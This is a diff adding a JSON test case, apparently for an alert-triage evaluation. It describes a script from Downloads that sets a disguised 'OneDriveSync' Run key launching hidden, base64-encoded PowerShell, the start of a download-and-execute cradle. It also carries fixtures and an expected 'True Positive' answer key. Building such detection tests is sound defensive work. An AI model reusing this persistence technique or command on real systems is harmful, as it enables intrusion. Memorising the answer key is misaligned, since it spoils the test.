@@ -1,0 +1,150 @@
+{
+ "name": "registry_run_encoded_powershell_tp",
+ "tags": [
+  "malicious"
+ ],
+ "why": "A .js from Downloads writes a Run key named like OneDrive that runs hidden encoded PowerShell; first seen.",
+ "alert": {
+  "_id": "case-registry_run_encoded_powershell_tp",
+  "_source": {
+   "@timestamp": "2026-11-18T09:14:07.000Z",
+   "kibana.alert.original_time": "2026-11-18T09:14:07.000Z",
+   "kibana.alert.rule.rule_id": "54902e45-3467-49a4-8abc-529f2c8cfb80",
+   "kibana.alert.rule.name": "Uncommon Registry Persistence Change",
+   "kibana.alert.rule.type": "eql",
+   "kibana.alert.severity": "medium",
+   "kibana.alert.risk_score": 47,
+   "kibana.alert.reason": "registry event with process wscript.exe, by pnovak on ws-207 created medium alert Uncommon Registry Persistence Change.",
+   "kibana.alert.rule.threat": [
+    {
+     "framework": "MITRE ATT&CK",
+     "tactic": {
+      "name": "Persistence"
+     },
+     "technique": []
+    }
+   ],
+   "host": {
+    "name": "ws-207",
+    "os": {
+     "name": "Windows"
+    }
+   },
+   "process": {
+    "name": "wscript.exe",
+    "executable": "C:\\Windows\\System32\\wscript.exe",
+    "command_line": "\"C:\\Windows\\System32\\WScript.exe\" \"C:\\Users\\pnovak\\Downloads\\Scan_0412.js\"",
+    "entity_id": "{R-WSC-1}",
+    "parent": {
+     "name": "explorer.exe",
+     "executable": "C:\\Windows\\explorer.exe",
+     "command_line": "C:\\Windows\\Explorer.EXE",
+     "entity_id": "{PARENT-0001}"
+    },
+    "code_signature": {
+     "trusted": true,
+     "subject_name": "Microsoft Windows"
+    }
+   },
+   "user": {
+    "name": "pnovak"
+   },
+   "event": {
+    "category": [
+     "registry"
+    ],
+    "type": [
+     "change"
+    ]
+   },
+   "registry": {
+    "path": "HKEY_USERS\\S-1-5-21-2222\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\OneDriveSync",
+    "value": "OneDriveSync",
+    "data": {
+     "strings": [
+      "powershell.exe -w hidden -nop -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkA"
+     ]
+    }
+   }
+  }
+ },
+ "fixtures": {
+  "get_process_tree": [
+   {
+    "match": {},
+    "result": {
+     "process": {
+      "process.name": "wscript.exe",
+      "process.command_line": "\"C:\\Windows\\System32\\WScript.exe\" \"C:\\Users\\pnovak\\Downloads\\Scan_0412.js\"",
+      "user.name": "pnovak"
+     },
+     "ancestors_oldest_last": [
+      {
+       "process.name": "explorer.exe",
+       "process.command_line": "C:\\Windows\\Explorer.EXE",
+       "user.name": "pnovak"
+      }
+     ],
+     "children": [
+      {
+       "process.name": "powershell.exe",
+       "process.command_line": "powershell.exe -w hidden -nop -enc SQBFAFgAIAAo...",
+       "count": 1
+      }
+     ],
+     "children_total": 1,
+     "children_distinct": 1
+    }
+   }
+  ],
+  "get_related_alerts": [
+   {
+    "match": {},
+    "result": {
+     "total_alerts": 2,
+     "distinct_rules": 2,
+     "rules": [
+      {
+       "rule": "Uncommon Registry Persistence Change",
+       "count": 1,
+       "severity": "medium",
+       "tactics": [
+        "Persistence"
+       ]
+      },
+      {
+       "rule": "Windows Script Execution from Archive",
+       "count": 1,
+       "severity": "medium",
+       "tactics": [
+        "Execution"
+       ]
+      }
+     ],
+     "note": "includes the alert under investigation itself"
+    }
+   }
+  ],
+  "get_baseline": [
+   {
+    "match": {},
+    "result": {
+     "scope": "all hosts",
+     "days": 30,
+     "total_executions": 0,
+     "distinct_hosts": 0,
+     "days_with_activity": 0,
+     "first_seen": null,
+     "last_seen": "2026-11-18T09:14:07.000Z",
+     "top_users": [],
+     "top_parents": []
+    }
+   }
+  ]
+ },
+ "expected": {
+  "verdict": "True Positive",
+  "acceptable": [],
+  "must_escalate": true
+ }
+}
